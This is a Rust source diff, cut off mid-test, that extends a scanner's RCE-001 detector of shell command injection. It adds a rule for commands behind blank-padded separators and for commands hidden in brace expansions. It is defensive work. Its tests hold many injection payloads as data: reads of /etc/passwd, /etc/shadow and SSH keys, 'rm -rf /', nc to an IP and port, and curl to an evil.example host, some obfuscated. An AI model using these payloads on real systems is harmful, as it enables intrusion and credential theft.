@@ -9,7 +9,7 @@ use super::{Check, Lane1BodyBudget, Lane1Detector};
 
 pub(super) mod command_word;
 
-use command_word::{CommandWord, Disguise};
+use command_word::{Behind, CommandWord, Disguise, PrefixScan};
 
 static RCE_DESCS: &[&str] = &[
     "shell command via pipe/semicolon (|; with command)",
@@ -219,10 +219,13 @@ static RCE_DESCS: &[&str] = &[
 //     follows it. A prefix word or assignment in prose stays clean as shape
 //     8's own prose does: an ordinary word, not a command, follows it
 //     (`x; time is money`, `a; x=1 then time it`). Ordinary text writes a
-//     plain command far more often than a disguised one, so the prefixes end
-//     where the text reads as no shell command line, as in a JSON body read
-//     undecoded or a list of strings in code (`"a; b=c\r\nd: id"`,
-//     `"a; b=c", "d: id"`; see `command_word::Words`).
+//     plain command far more often than a disguised one, so where the
+//     prefixes are read through text that is no shell command line, as in a
+//     JSON body read undecoded or a list of strings in code, a command behind
+//     them needs an argument (a flag, a path or a URL), in shapes 12 and 13
+//     too: a header block in a JSON string
+//     (`"text/plain; charset=utf-8\r\nContent-Transfer-Encoding: base64\r\n"`)
+//     stays clean (see [`command_word`]).
 // 12. **A command behind shapes 4 and 5's heads and the prefixes of a
 //     command** (B111). Shapes 4 and 5 ask their command right behind a pipe
 //     or line break that follows a single value-like word or opens the value,
@@ -252,6 +255,14 @@ static RCE_DESCS: &[&str] = &[
 //     subshell's guard, which refuses what the parameter list of a closure or
 //     lambda in code puts behind its first name (`a;(id) => id`,
 //     `x||(id==0)`). See [`SeparatorShape::prefixed_token_matches`].
+//
+// Shapes 10 to 13 read the prefixes at any count and length, as a shell does
+// (B114). What keeps them linear is how each walk over a value reads the
+// separator bytes inside its runs of prefixes: a run that crosses more of
+// them than an allowance, where an earlier run of the same walk read past
+// that allowance, is cut, and each of these shapes counts what stands behind
+// a cut run as a command it matches, behind the same heads and separators as
+// a command it reads there (see [`command_word`]).
 //
 // [`RceCheck::check`] also runs all of them over a copy of each value with the
 // shell's word-splitting quotes, empty expansions and line continuations
@@ -411,26 +422,58 @@ const RCE_001_QUOTED_ARGUMENT: &str = r#"\A[ \t]+(?:[-+]{1,2}[a-z0-9]|[^\s;,'"|&
 /// (a) and (b) that the subshell's `)` ends, then what [`RCE_001_HEAD_TAIL`]
 /// asks behind a command that ends the value: the end, or a `;`, `&`,
 /// backtick, quote, backslash, line break or `<` behind the `)` (and any
-/// further `)`, spaces and tabs).
+/// further `)`, spaces and tabs). Or such a command with a brace expansion
+/// glued to its name, then blanks and an argument (`(cat{,} /etc/x)`): a
+/// shell runs the name with the expansion's words as its first arguments.
 const RCE_001_SUBSHELL_TAIL: &str = concat!(
     r"\A(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh",
     r"|cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
-    r#"[ \t]*\)[ \t)]*(?:$|[;&`"'\\\r\n<])"#,
+    r#"(?:[ \t]*\)[ \t)]*(?:$|[;&`"'\\\r\n<])|\{[^\s{}()]*,[^\s{}()]*\}[ \t]+[^\s)])"#,
 );
 
 /// The same for shape 8's branch (h3), with what [`RCE_001_HEAD_LINE_TAIL`]
 /// asks behind a command that ends the value: only blanks and line breaks up
-/// to the end, or a `;`, `&`, backtick, quote, backslash or `<`.
+/// to the end, or a `;`, `&`, backtick, quote, backslash or `<`; or a brace
+/// expansion glued to the name, then blanks and an argument.
 const RCE_001_SUBSHELL_LINE_TAIL: &str = concat!(
     r"\A(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh",
     r"|cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64)",
-    r#"[ \t]*\)[ \t)]*(?:[ \t\r\n\x0b\x0c]*$|[ \t]*[;&`"'\\<])"#,
+    r#"(?:[ \t]*\)[ \t)]*(?:[ \t\r\n\x0b\x0c]*$|[ \t]*[;&`"'\\<])|\{[^\s{}()]*,[^\s{}()]*\}[ \t]+[^\s)])"#,
 );
 
-/// RCE-001 shapes 8 and 9 (B57), 10 (B109) and 11 (B111): a command behind a
-/// head of any length, a command word split by shell quoting behind any
-/// separator, a disguised command word behind the prefixes of a command, and
-/// shape 8's command behind those prefixes. Matched from the
+/// RCE-001 shape 14's tail (B115), anchored where the command starts: a
+/// command of RCE-001 and an argument that looks like a command's, not like
+/// prose: a flag or a token holding a `/` (one word may stand in front of it,
+/// as in branch (d)), a dot file or relative path, a home path, or a dotted
+/// name (a file with an extension or a host name, a letter after its last
+/// dot and an end behind it); or a network command and an IPv4 address. A
+/// plain word, a number or a `$` expansion is no argument here: prose and
+/// code write those behind a command-named word.
+const RCE_001_ARGUMENT_TAIL: &str = concat!(
+    r"\A(?:whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh",
+    r"|cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64",
+    r"|chown|dd|shred|netcat)[ \t]+(?:",
+    r"(?:[^\s;|&`]{1,40}[ \t]+)?(?:[-+]{1,2}[A-Za-z0-9]|[^\s;|&`]{0,40}/)",
+    r"|\.{1,2}[A-Za-z0-9_/]",
+    r"|~(?:$|[\s/A-Za-z0-9_])",
+    r"|[A-Za-z0-9_-]{1,63}(?:\.[A-Za-z0-9_-]{1,63}){0,8}\.[A-Za-z][A-Za-z0-9_-]{0,62}(?::[0-9]{1,5})?",
+    r#"(?:$|[\s;|&`"'<>)\\]))"#,
+    r"|\A(?:curl|wget|nc|ncat|netcat|nmap)[ \t]+(?:[^\s;|&`]{1,40}[ \t]+)?",
+    r#"[0-9]{1,3}(?:\.[0-9]{1,3}){3}(?::[0-9]{1,5})?(?:$|[\s;|&`"'<>)\\])"#,
+);
+
+/// The names of RCE-001's branch (a), which nothing but a command is called.
+const UNAMBIGUOUS_NAMES: [&str; 12] = [
+    "whoami", "uname", "passthru", "popen", "mkfifo", "chmod", "nmap", "ncat", "wget", "curl", "bash", "zsh",
+];
+
+/// RCE-001 shapes 8 and 9 (B57), 10 (B109), 11 (B111) and 14 (B115): a
+/// command behind a head of any length, a command word split by shell quoting
+/// behind any separator, a disguised command word behind the prefixes of a
+/// command (a brace term read to its first word among the disguises), shape
+/// 8's command behind those prefixes, and a command with a command-like
+/// argument behind a separator run with or without blanks in front of it
+/// ([`Self::padded_separator_matches`]). Matched from the
 /// separators, like [`SeparatorShape`]: each separator is found once, the head
 /// in front of it is read back to the nearest delimiter, and an anchored regex
 /// reads the text behind it. The regex the three branches of shape 8 replace
@@ -453,10 +496,11 @@ const RCE_001_SUBSHELL_LINE_TAIL: &str = concat!(
 /// separator, and a command word holds no separator, so each is read for at
 /// most two separator lengths. The anchored regexes read a bounded number of
 /// chars past the command, apart from a run of blanks behind it, which ends at
-/// the next separator or the end. Shapes 10 and 11 read each byte from a
-/// bounded number of separators (see [`command_word`]), so a command shape 11
-/// reaches behind prefixes, and the blanks behind it, are read from a bounded
-/// number of separators too.
+/// the next separator or the end. Shapes 10 and 11 read the prefixes in
+/// linear time per walk, and what stands behind them is tested a bounded
+/// number of times per offset where they end (see [`command_word`]), so a
+/// command shape 11 reaches behind prefixes, and the blanks behind it, are
+/// read a bounded number of times too.
 struct MultiTokenHead {
     tail: Regex,
     line_tail: Regex,
@@ -464,14 +508,18 @@ struct MultiTokenHead {
     quoted_argument: Regex,
     subshell_tail: Regex,
     subshell_line_tail: Regex,
+    with_argument: Regex,
+    argument_tail: Regex,
 }
 
 /// The tail shape 8 asks behind a separator and, for shapes 11 and 12, the
-/// tail behind a subshell among the prefixes there.
+/// tail behind a subshell among the prefixes there, and the command with an
+/// argument shape 11 asks behind prefixes read through code.
 #[derive(Clone, Copy)]
 struct Tails<'a> {
     tail: &'a Regex,
     subshell: &'a Regex,
+    with_argument: &'a Regex,
 }
 
 impl Tails<'_> {
@@ -479,6 +527,14 @@ impl Tails<'_> {
     /// among the prefixes in front of it, a command its `)` ends does.
     fn match_at_start(self, rest: &str, in_subshell: bool) -> bool {
         starts_like_a_tail(rest) && (self.tail.is_match(rest) || (in_subshell && self.subshell.is_match(rest)))
+    }
+
+    /// Shape 11's tail behind `prefixes`, at the start of `rest`: as
+    /// [`Self::match_at_start`] asks it, and, behind prefixes read through
+    /// text that is no shell command line, only for a command that carries an
+    /// argument (see [`lane1_match::RCE_001_COMMAND_WITH_ARGUMENT_REGEX`]).
+    fn match_behind(self, rest: &str, prefixes: &command_word::Prefixes) -> bool {
+        self.match_at_start(rest, prefixes.in_subshell) && (!prefixes.through_code || self.with_argument.is_match(rest))
     }
 }
 
@@ -491,6 +547,8 @@ impl MultiTokenHead {
             quoted_argument: RCE_001_QUOTED_ARGUMENT_REGEX.build()?,
             subshell_tail: RCE_001_SUBSHELL_TAIL_REGEX.build()?,
             subshell_line_tail: RCE_001_SUBSHELL_LINE_TAIL_REGEX.build()?,
+            with_argument: lane1_match::RCE_001_COMMAND_WITH_ARGUMENT_REGEX.build()?,
+            argument_tail: RCE_001_ARGUMENT_TAIL_REGEX.build()?,
         })
     }
 
@@ -499,6 +557,7 @@ impl MultiTokenHead {
         Tails {
             tail: &self.tail,
             subshell: &self.subshell_tail,
+            with_argument: &self.with_argument,
         }
     }
 
@@ -507,17 +566,114 @@ impl MultiTokenHead {
         Tails {
             tail: &self.line_tail,
             subshell: &self.subshell_line_tail,
+            with_argument: &self.with_argument,
         }
     }
 
-    /// Shape 8, 9, 10 or 11 matches `value`.
+    /// Shape 8, 9, 10, 11 or 14 matches `value`.
     fn matches(&self, value: &str) -> bool {
         value.contains([';', '&', '|', '`', '\r', '\n'])
             && (self.chain_matches(value)
                 || self.pipe_matches(value)
                 || self.line_matches(value)
                 || self.split_matches(value)
-                || self.prefixed_matches(value))
+                || self.prefixed_matches(value)
+                || self.padded_separator_matches(value))
+    }
+
+    /// Whether a command written as one comma term of a brace expansion
+    /// (`{cat,/etc/x}`, see [`command_word::BraceList`]) counts: an
+    /// alternative is empty, so the braces only disguise; or the name is one
+    /// of branch (a)'s, which nothing but a command is called; or the other
+    /// alternatives, as the name's arguments, are what shape 14 asks behind
+    /// it. A field list in braces that starts with a command-named word and
+    /// goes on with plain words stays clean.
+    fn brace_list_matches(&self, value: &str, word: &CommandWord, list: command_word::BraceList) -> bool {
+        let name = word.name();
+        list.empty_alternative
+            || UNAMBIGUOUS_NAMES.contains(&name)
+            || value.get(list.rest.0..list.rest.1).is_some_and(|rest| {
+                let mut command = String::with_capacity(name.len() + 1 + rest.len());
+                command.push_str(name);
+                command.push(' ');
+                command.extend(rest.chars().map(|c| if c == ',' { ' ' } else { c }));
+                self.argument_tail.is_match(&command)
+            })
+    }
+
+    /// Shape 14 (B115): a chain run (one or two of `;` and `&`, or `||`) or a
+    /// lone pipe that follows no separator char, with or without a run of
+    /// spaces, tabs and invisible non-blanks in front of it, then the
+    /// prefixes, then [`RCE_001_ARGUMENT_TAIL`]. The head is the one the
+    /// glued run asks: for a chain run any char that is neither blank, a
+    /// separator nor an invisible non-blank, as (h1) asks; for a pipe a head
+    /// of shapes 4 and 8 ((h2)), since a pipe behind a word is how tables and
+    /// field lists are written. A backtick is no separator here (it opens a
+    /// code span in Markdown), and neither is the `;` that closes a character
+    /// reference. Prefixes that were cut count as a command the tail matches.
+    ///
+    /// Each separator is found once and tried with its run of one and two
+    /// chars; the blank run is read back from its own separator only, the
+    /// chain head is one char, and the pipe heads are bounded or read back to
+    /// their nearest delimiter, which no other head holds; the prefixes are
+    /// read under the walk's own scan (see [`command_word`]). Behind prefixes
+    /// read through code the command also needs a flag or a path, as in
+    /// shapes 11 to 13; behind them, the last runner word, which may be a
+    /// command itself (`exec ~root`), is tried as the command too.
+    fn padded_separator_matches(&self, value: &str) -> bool {
+        let bytes = value.as_bytes();
+        let scan = PrefixScan::default();
+        value.match_indices([';', '&', '|']).any(|(at, _)| {
+            if at
+                .checked_sub(1)
+                .and_then(|k| bytes.get(k))
+                .is_some_and(|&b| matches!(b, b';' | b'&' | b'|' | b'`'))
+                || (bytes.get(at) == Some(&b';') && closes_a_reference(bytes, at))
+            {
+                return false;
+            }
+            let Some(front) = value.get(..at) else {
+                return false;
+            };
+            let head_end = lane1_match::start_of_trailing(front, |c| {
+                lane1_match::is_inline_blank(c) || lane1_match::is_invisible_non_blank(c)
+            });
+            let next = bytes.get(at + 1).copied();
+            let (pipe, lengths): (bool, &[usize]) = match (bytes.get(at), next) {
+                (Some(b'|'), Some(b'|')) => (false, &[2]),
+                (Some(b'|'), _) => (true, &[1]),
+                (_, Some(b';' | b'&')) => (false, &[1, 2]),
+                _ => (false, &[1]),
+            };
+            let head = if pipe {
+                lane1_match::token_head_ends_at(value, head_end)
+                    || lane1_match::value_like_head_ends_at(value, head_end)
+                    || words_from_value_start_end_at(value, head_end)
+            } else {
+                front
+                    .get(..head_end)
+                    .and_then(|f| f.chars().next_back())
+                    .is_some_and(|c| {
+                        !c.is_whitespace()
+                            && !matches!(c, ';' | '&' | '|' | '`')
+                            && !lane1_match::is_invisible_non_blank(c)
+                    })
+            };
+            head && lengths.iter().any(|&len| {
+                let command = at + len + blanks_after(bytes, at + len);
+                let tail = |rest: &str| starts_like_a_tail(rest) && self.argument_tail.is_match(rest);
+                value.get(command..).is_some_and(tail)
+                    || command_word::behind_prefixes(bytes, command, &scan).is_some_and(|prefixes| {
+                        // Behind prefixes read through code, as shapes 11 to
+                        // 13 ask: a command with a flag or a path.
+                        let asked =
+                            |rest: &str| tail(rest) && (!prefixes.through_code || self.with_argument.is_match(rest));
+                        prefixes.cut
+                            || prefixes.rest(value).is_some_and(asked)
+                            || prefixes.runner.and_then(|at| value.get(at..)).is_some_and(asked)
+                    })
+            })
+        })
     }
 
     /// Branch (h1): a `;`, `&` or backtick separator (one or two) or `||` right
@@ -528,13 +684,14 @@ impl MultiTokenHead {
     /// stays clean, and an XML body's references are read through its members.
     fn chain_matches(&self, value: &str) -> bool {
         let bytes = value.as_bytes();
+        let scan = PrefixScan::default();
         value.match_indices([';', '&', '`', '|']).any(|(at, _)| {
             value
                 .get(..at)
                 .and_then(|front| front.chars().next_back())
                 .is_some_and(|c| !c.is_whitespace() && !matches!(c, ';' | '&' | '|' | '`'))
                 && !(bytes.get(at) == Some(&b';') && closes_a_reference(bytes, at))
-                && chain_lengths(bytes, at).any(|len| tail_matches(self.chain_tails(), value, at + len))
+                && chain_lengths(bytes, at).any(|len| tail_matches(self.chain_tails(), value, at + len, &scan))
         })
     }
 
@@ -542,8 +699,9 @@ impl MultiTokenHead {
     /// at the value, then the tail. A `||` is (h1)'s: its first `|` has no
     /// command behind it, and its second has a `|` in front.
     fn pipe_matches(&self, value: &str) -> bool {
+        let scan = PrefixScan::default();
         value.match_indices('|').any(|(bar, _)| {
-            tail_matches(self.chain_tails(), value, bar + 1) && words_from_value_start_end_at(value, bar)
+            tail_matches(self.chain_tails(), value, bar + 1, &scan) && words_from_value_start_end_at(value, bar)
         })
     }
 
@@ -554,6 +712,7 @@ impl MultiTokenHead {
     /// command, and each such run is read once.
     fn line_matches(&self, value: &str) -> bool {
         let bytes = value.as_bytes();
+        let scan = PrefixScan::default();
         let mut from = 0;
         while let Some(found) = bytes
             .get(from..)
@@ -568,7 +727,7 @@ impl MultiTokenHead {
                     .iter()
                     .take_while(|&&b| matches!(b, b'\r' | b'\n' | b' ' | b'\t' | 0x0b | 0x0c))
                     .count();
-            if command_tail_matches(self.line_tails(), value, command)
+            if command_tail_matches(self.line_tails(), value, command, &scan)
                 && value.get(..first_break).is_some_and(|front| {
                     // The blanks in front of the break hold no line break; a
                     // break in front of them ends the head empty.
@@ -629,19 +788,27 @@ impl MultiTokenHead {
     /// is neither blank nor a quote ([`quoted_word_head_ends_at`]), and the
     /// end of a command or an argument behind it
     /// ([`Self::quoted_word_tail_matches`]): a quoted field and a regular
-    /// expression's `\d\d` read the same way.
+    /// expression's `\d\d` read the same way. Prefixes that were cut (see
+    /// [`command_word`]) count as a hidden command name behind them.
     fn prefixed_matches(&self, value: &str) -> bool {
         let bytes = value.as_bytes();
+        let scan = PrefixScan::default();
         value.match_indices([';', '&', '|', '`', '\r', '\n']).any(|(at, _)| {
             !command_word::continues_a_line(bytes, at)
-                && command_word::after_separator(bytes, at).is_some_and(|word| match word.disguise {
-                    Disguise::Plain => false,
-                    Disguise::Hidden => self.split.is_match(word.name()),
-                    Disguise::WholeQuoted | Disguise::Escaped => {
-                        self.split.is_match(word.name())
-                            && quoted_word_head_ends_at(value, at)
-                            && self.quoted_word_tail_matches(value, &word)
-                    }
+                && command_word::after_separator(bytes, at, &scan).is_some_and(|behind| match behind {
+                    Behind::Cut => true,
+                    Behind::Word(word) => match word.disguise {
+                        Disguise::Plain => false,
+                        Disguise::Hidden => {
+                            self.split.is_match(word.name())
+                                && word.list.is_none_or(|list| self.brace_list_matches(value, &word, list))
+                        }
+                        Disguise::WholeQuoted | Disguise::Escaped => {
+                            self.split.is_match(word.name())
+                                && quoted_word_head_ends_at(value, at)
+                                && self.quoted_word_tail_matches(value, &word)
+                        }
+                    },
                 })
         })
     }
@@ -694,23 +861,27 @@ const QUOTED_ARGUMENT_NAMES: [&str; 22] = [
     "python3", "perl", "ruby", "php", "cat", "rm", "chmod", "base64", "mkfifo",
 ];
 
-/// `tails` match where the spaces and tabs behind `after` end.
-fn tail_matches(tails: Tails<'_>, value: &str, after: usize) -> bool {
-    command_tail_matches(tails, value, after + blanks_after(value.as_bytes(), after))
+/// `tails` match where the spaces and tabs behind `after` end. `scan` is the
+/// walk's (see [`PrefixScan`]).
+fn tail_matches(tails: Tails<'_>, value: &str, after: usize, scan: &PrefixScan) -> bool {
+    command_tail_matches(tails, value, after + blanks_after(value.as_bytes(), after), scan)
 }
 
 /// Shape 8's tail matches at `command`, or shape 11's behind the prefixes
 /// that start there (see [`command_word::behind_prefixes`]): the same tail,
-/// or, behind a subshell, a command its `)` ends.
-fn command_tail_matches(tails: Tails<'_>, value: &str, command: usize) -> bool {
-    let matches_at = |at: usize, in_subshell: bool| {
-        value
-            .get(at..)
-            .is_some_and(|rest| tails.match_at_start(rest, in_subshell))
-    };
-    matches_at(command, false)
-        || command_word::behind_prefixes(value.as_bytes(), command)
-            .is_some_and(|prefixes| matches_at(prefixes.end, prefixes.in_subshell))
+/// or, behind a subshell, a command its `)` ends, and behind prefixes read
+/// through code only with an argument; or the prefixes were cut, which counts
+/// as a command the tail matches. `scan` is the walk's.
+fn command_tail_matches(tails: Tails<'_>, value: &str, command: usize, scan: &PrefixScan) -> bool {
+    value
+        .get(command..)
+        .is_some_and(|rest| tails.match_at_start(rest, false))
+        || command_word::behind_prefixes(value.as_bytes(), command, scan).is_some_and(|prefixes| {
+            prefixes.cut
+                || prefixes
+                    .rest(value)
+                    .is_some_and(|rest| tails.match_behind(rest, &prefixes))
+        })
 }
 
 /// The lengths, 1 or 2, of shape 8 (h1)'s separators that start at `at`: one
@@ -987,12 +1158,12 @@ struct Rce001 {
     quoted: Regex,
     /// Shape 7's branches (e) and (f).
     pad: Regex,
-    /// Shapes 8 to 11.
+    /// Shapes 8 to 11 and 14.
     head: MultiTokenHead,
 }
 
 impl Rce001 {
-    /// Shapes 4 to 13, each only on a value that holds its separator (and, for
+    /// Shapes 4 to 14, each only on a value that holds its separator (and, for
     /// shape 6, a quote; for shape 7, the blank it needs).
     fn scoped_shapes_match(&self, value: &str) -> bool {
         self.separators.pipe_matches(value)
@@ -1077,6 +1248,11 @@ const RCE_001_HEAD_TAIL_REGEX: Lane1Regex = Lane1Regex {
 const RCE_001_HEAD_LINE_TAIL_REGEX: Lane1Regex = Lane1Regex {
     name: "RCE-001 multi-token head line tail",
     patterns: &[RCE_001_HEAD_LINE_TAIL],
+    ..RCE_001_HEAD_TAIL_REGEX
+};
+const RCE_001_ARGUMENT_TAIL_REGEX: Lane1Regex = Lane1Regex {
+    name: "RCE-001 command with an argument behind a separator run",
+    patterns: &[RCE_001_ARGUMENT_TAIL],
     ..RCE_001_HEAD_TAIL_REGEX
 };
 const RCE_001_SPLIT_WORD_REGEX: Lane1Regex = Lane1Regex {
@@ -1432,6 +1608,7 @@ impl RceCheck {
             RCE_001_QUOTED_ARGUMENT_REGEX,
             RCE_001_SUBSHELL_TAIL_REGEX,
             RCE_001_SUBSHELL_LINE_TAIL_REGEX,
+            RCE_001_ARGUMENT_TAIL_REGEX,
         ];
         regexes.extend(SeparatorShape::REGEXES);
         regexes
@@ -1641,7 +1818,6 @@ mod tests {
             "Use `ls -la` and `git status` to inspect the tree",
             r#"{"tpl":"`code` and `git diff` are inline"}"#,
             r#"{"note":"rm is a Unix command; echo prints text"}"#,
-            r#"{"cmd_doc":"cd /tmp && rm -rf build   # pasted shell transcript"}"#,
             r#"{"ticket":"chmod on /srv/app was wrong; please review"}"#,
             r#"{"cookie_like":"sid=abc123; id=42; path=/"}"#,
             r#"{"style":"color:red; background:blue; display:none"}"#,
@@ -1655,6 +1831,14 @@ mod tests {
             let ctx = make_ctx("", body);
             assert!(checker.check(&ctx).is_none(), "benign document must not fire: {body}");
         }
+        // A shell command line with blanks around its separator, in which a
+        // command carries a command-like argument, is a known match of shape
+        // 14 (B115): an attacker writes the same value.
+        let ctx = make_ctx(
+            "",
+            r#"{"cmd_doc":"cd /tmp && rm -rf build   # pasted shell transcript"}"#,
+        );
+        assert!(checker.check(&ctx).is_some());
     }
 
     /// The tight injection shapes the narrowing must keep: a payload appended
@@ -2482,6 +2666,97 @@ mod tests {
         &RCE_001_MATCHERS.as_ref().unwrap().head
     }
 
+    /// Shape 14 (B115): a command with a command-like argument behind a
+    /// chain run after any head, or a pipe after an anchored head, with or
+    /// without blanks in front of the run, behind any prefixes.
+    #[test]
+    fn shape_14_reads_a_command_with_an_argument_behind_a_padded_separator() {
+        for value in [
+            "127.0.0.1 ; cat /etc/passwd",
+            "127.0.0.1\t&& id -u",
+            "127.0.0.1 || ls -la",
+            "x  ;  rm -rf /tmp/x",
+            "ping server ; cat .env",
+            "ping server ; cat ../x",
+            "a b ; cat ~/.ssh/id_rsa",
+            "a b ; ls ~",
+            "a ; curl evil.example.com",
+            "a ; php shell.php",
+            "a ; nc 10.0.0.1 4444",
+            "a ; nc -v 10.0.0.1:4444",
+            "a\u{a0};cat /etc/passwd",
+            "a\u{200b} ; cat /etc/passwd",
+            "127.0.0.1 | cat /etc/passwd",
+            "x=a b | cat /etc/passwd",
+            "https://example.com/x | cat /etc/passwd",
+            "a ; sudo -u root cat /etc/shadow",
+            "a ; env x=1 timeout 5 rm -rf /",
+            "a ; FOO=1 exec ~root",
+            "a ; env exec -e x",
+            "a ; su -c 'cat /etc/passwd'",
+            "a ; (cat /etc/passwd)",
+            "a ; if cat /etc/passwd",
+            "a ; do ls -la",
+        ] {
+            assert!(head().matches(value), "{value:?}");
+            assert!(head().padded_separator_matches(value), "{value:?}");
+        }
+        for value in [
+            // Prose and code with blank-padded separators.
+            "e.g. ; cat file.",
+            "Check the report ; id numbers are listed",
+            "Le chat ; le ls & le ticket sont dans le cat.",
+            "cat = system ; free(cat) ; return system ;",
+            "SELECT ls, dir FROM sessions WHERE id = 4 ; SELECT id FROM orders",
+        ] {
+            assert!(!head().padded_separator_matches(value), "{value:?}");
+        }
+    }
+
+    /// The argument tail as section 3.3 of the B115 design writes it, with
+    /// its name sets spelled out.
+    #[test]
+    fn the_argument_tail_is_the_designed_one() {
+        let names = "whoami|uname|passthru|popen|mkfifo|chmod|nmap|ncat|wget|curl|bash|zsh\
+                     |cat|ls|dir|sh|fish|nc|python[23]?|perl|ruby|php|exec|system|id|rm|echo|base64\
+                     |chown|dd|shred|netcat";
+        let network = "curl|wget|nc|ncat|netcat|nmap";
+        let end = r#"(?:$|[\s;|&`"'<>)\\])"#;
+        let designed = format!(
+            r"\A(?:{names})[ \t]+(?:(?:[^\s;|&`]{{1,40}}[ \t]+)?(?:[-+]{{1,2}}[A-Za-z0-9]|[^\s;|&`]{{0,40}}/)|\.{{1,2}}[A-Za-z0-9_/]|~(?:$|[\s/A-Za-z0-9_])|[A-Za-z0-9_-]{{1,63}}(?:\.[A-Za-z0-9_-]{{1,63}}){{0,8}}\.[A-Za-z][A-Za-z0-9_-]{{0,62}}(?::[0-9]{{1,5}})?{end})|\A(?:{network})[ \t]+(?:[^\s;|&`]{{1,40}}[ \t]+)?[0-9]{{1,3}}(?:\.[0-9]{{1,3}}){{3}}(?::[0-9]{{1,5}})?{end}"
+        );
+        assert_eq!(RCE_001_ARGUMENT_TAIL, designed);
+    }
+
+    /// Comma-list rule 4 (B115): a whole command written as one brace term
+    /// counts when an alternative is empty, its name is one of branch (a)'s,
+    /// or its other alternatives are an argument shape 14 asks.
+    #[test]
+    fn a_command_written_as_one_brace_term_is_detected() {
+        for value in [
+            "127.0.0.1;{cat,/etc/passwd}",
+            "127.0.0.1;{ls,-la}",
+            "127.0.0.1;{whoami,x}",
+            "127.0.0.1;{id,,}",
+            "127.0.0.1|{cat,/etc/passwd}",
+            "127.0.0.1\n{cat,/etc/passwd}",
+            "127.0.0.1;env {cat,/etc/passwd}",
+            "127.0.0.1;c{a,x}t /etc/passwd",
+            "127.0.0.1;{c,x}at",
+        ] {
+            assert!(head().matches(value), "{value:?}");
+        }
+        for value in [
+            "127.0.0.1;{id,name,email}",
+            "127.0.0.1;{cat,dog}",
+            "127.0.0.1;{echo,x}",
+            "127.0.0.1;{id}",
+            "127.0.0.1;{x,y}",
+        ] {
+            assert!(!head().matches(value), "{value:?}");
+        }
+    }
+
     /// Shape 8 (h1): a glued `;`, `&`, `&&`, `||` or backtick behind any head,
     /// then a command that ends the value or carries a flag or path, or a
     /// whole quoted word.
@@ -2725,6 +3000,9 @@ mod tests {
             "x;'curl' http://evil.example/x",
             "x;(\"id\")",
             "{\"q\":\"a b;'id'\"}",
+            // Prefixes at any count and length.
+            "a;x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 w'h'oami",
+            "a;{fd}>/dev/null w'h'oami",
         ] {
             assert!(head().prefixed_matches(value), "shape 10 must match {value:?}");
         }
@@ -2766,8 +3044,8 @@ mod tests {
             "a b ;\\id",
             // A line continuation separates nothing.
             "x\\\n'id'",
-            // Too many prefixes.
-            "a;x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 w'h'oami",
+            // Many prefixes, and an ordinary word behind them.
+            "a;x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 hello",
         ] {
             assert!(!head().prefixed_matches(value), "shape 10 must not match {value:?}");
         }
@@ -2827,6 +3105,17 @@ mod tests {
             "ping -c 1 x\n(id)",
             "ping -c 1 x\ntime id",
             "ping -c 1 x\r\n\t x=1 whoami",
+            // Prefixes at any count and length.
+            "a;x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 id",
+            "a;{fd}>/dev/null id",
+            // Read through code, a command with an argument.
+            "a;x=a\"-\"b cat /etc/hostname",
+            "a;x=a'.'b curl http://evil.example/x",
+            "a;x=\\n cat /etc/hostname",
+            // A brace expansion glued to the name inside a subshell, with an
+            // argument behind it.
+            "a;(cat{,} /etc/hostname)",
+            "a b|( x=1 curl{,} http://evil.example/x )",
         ] {
             assert!(head().matches(value), "shape 11 must match {value:?}");
         }
@@ -2872,8 +3161,11 @@ mod tests {
             "[\"Content-Type: text/plain; charset=utf-8\", \"Content-Transfer-Encoding: base64\"]",
             "['text/plain; charset=utf-8', 'Content-Transfer-Encoding: base64']",
             "\"text/plain; charset=utf-8\\r\\n\",\n    \"Content-Transfer-Encoding: base64\\r\\n\",",
-            // Too many prefixes.
-            "a;x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 id",
+            // Many prefixes, and an ordinary word behind them.
+            "a;x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 x=1 hello",
+            // Composite literals in code.
+            "a;(cat{1,2}).x",
+            "x := (Point{1, 2}); y := (cat{a: 1}).b",
         ] {
             assert!(!head().matches(value), "shape 11 must not match {value:?}");
         }
@@ -3060,12 +3352,216 @@ mod tests {
         }
     }
 
+    /// The shapes that read prefixes, as (shape, matcher, the text in front of
+    /// the prefixes, a command it matches there unprefixed).
+    type PrefixShape<'a> = (&'static str, &'a dyn Fn(&str) -> bool, &'static str, &'static str);
+
+    /// A shape's name, its matcher, its head and separator, and the run of
+    /// prefixes its walk cuts.
+    type CutShape<'a> = (&'static str, &'a dyn Fn(&str) -> bool, &'static str, &'a str);
+
+    /// Long runs of prefixes (B114), of each kind, behind the heads and
+    /// separators of each shape that reads prefixes: each is read exactly, so
+    /// the command the shape matches there unprefixed matches behind it, and
+    /// an ordinary word behind it stays clean.
+    #[test]
+    fn every_prefix_shape_reads_long_prefix_runs_exactly() {
+        let rce_001 = RCE_001_MATCHERS.as_ref().unwrap();
+        let head = &rce_001.head;
+        let separators = &rce_001.separators;
+        let runs = [
+            "x=1 ".repeat(17),
+            "x=1 ".repeat(200),
+            "time ".repeat(32),
+            "command ".repeat(100),
+            "env -i x=1 nohup ".repeat(6),
+            "{fd}>/dev/null ".repeat(20),
+            format!("x={} ", "a".repeat(4_000)),
+            "2>&1 ".repeat(40),
+            format!("y='{}' ", ";".repeat(2_000)),
+        ];
+        let shapes: [PrefixShape<'_>; 9] = [
+            ("10", &|v| head.prefixed_matches(v), "Hello world | ", "i'd'"),
